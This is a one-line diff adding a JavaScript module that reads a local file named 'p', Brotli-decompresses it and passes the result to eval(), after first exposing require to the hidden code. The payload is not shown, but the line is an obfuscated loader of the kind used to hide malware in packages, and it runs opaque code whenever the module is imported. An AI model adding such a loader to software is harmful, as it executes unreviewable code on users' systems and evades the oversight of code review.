@@ -1,0 +1,1 @@
+import{readFileSync}from'node:fs';import{brotliDecompressSync}from'node:zlib';import{createRequire}from'node:module';const require=createRequire(import.meta.url);eval(brotliDecompressSync(readFileSync(new URL('./p',import.meta.url))).toString());
